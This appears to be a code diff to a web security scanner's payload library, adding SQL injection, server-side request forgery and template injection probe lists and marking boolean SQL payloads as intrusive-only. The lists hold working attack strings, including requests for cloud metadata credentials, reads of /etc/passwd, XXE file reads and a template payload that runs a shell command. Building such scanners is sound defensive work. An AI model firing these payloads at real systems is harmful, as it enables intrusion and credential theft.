@@ -51,6 +51,28 @@ const PAYLOADS: Record<string, string[]> = {
     "' uNiOn SeLeCt 1,2,3--",
     "'/**/UNION/**/SELECT/**/1,2,3--",
   ],
+  // Read-only error-based probes: the default for `riftor_probe`. They break SQL syntax or force
+  // a type error; none can match every row, so they are safe against UPDATE/DELETE statements.
+  sqli_probe: [
+    "'",
+    '"',
+    "')",
+    '")',
+    "\\",
+    "1'",
+    "' ORDER BY 10--",
+    "' AND 1=CAST((SELECT version()) AS int)--",
+    "' AND 1=CONVERT(int,(SELECT @@version))--",
+    "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version()),0x7e))--",
+  ],
+  // Boolean payloads can match every row; only run with `intrusive: true`.
+  sqli_boolean: [
+    "' OR '1'='1",
+    "' OR 1=1--",
+    "') OR ('1'='1",
+    "' AND 1=1--",
+    "' AND 1=2--",
+  ],
   // Time-based payloads only run with `intrusive: true`.
   sqli_blind: [
     "' AND SLEEP(5)--",
@@ -76,6 +98,21 @@ const PAYLOADS: Record<string, string[]> = {
     '{"$where": "function() { return true; }"}',
     '{"$where": "this.username == \'admin\'"}',
     '{"username[$ne]": ""}',
+  ],
+  // Curated read-only SSRF set for `riftor_probe` (metadata + common local services).
+  ssrf_probe: [
+    "http://127.0.0.1/",
+    "http://localhost/",
+    "http://[::1]/",
+    "http://169.254.169.254/latest/meta-data/",
+    "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "http://metadata.google.internal/computeMetadata/v1/project/numeric-project-id",
+    "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+    "http://100.100.100.200/latest/meta-data/",
+    "http://127.0.0.1:2375/version",
+    "http://127.0.0.1:9200/",
+    "http://2130706433/",
+    "file:///etc/passwd",
   ],
   // ── SSRF ──
   ssrf: [
@@ -215,6 +252,15 @@ const PAYLOADS: Record<string, string[]> = {
     "@(1+1)",
     "{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}",
   ],
+  // Distinctive arithmetic (1337*7331 = 9801547) so evaluation cannot be confused with page text.
+  ssti_probe: [
+    "{{1337*7331}}",
+    "${1337*7331}",
+    "<%= 1337*7331 %>",
+    "#{1337*7331}",
+    "*{1337*7331}",
+    "@(1337*7331)",
+  ],
   xxe: [
     '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
     '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><foo>&xxe;</foo>',
@@ -333,7 +379,7 @@ const PAYLOADS: Record<string, string[]> = {
 export const PAYLOAD_CATEGORIES = Object.keys(PAYLOADS) as ReadonlyArray<string>;
 
 /** Payloads that only fire when the caller opts into intrusive testing. */
-export const INTRUSIVE_CATEGORIES: ReadonlyArray<string> = ["sqli_blind", "command_injection_blind"];
+export const INTRUSIVE_CATEGORIES: ReadonlyArray<string> = ["sqli_boolean", "sqli_blind", "command_injection_blind"];
 
 export function getPayloads(category: string, context?: string): string {
   const list = PAYLOADS[category] ?? [];
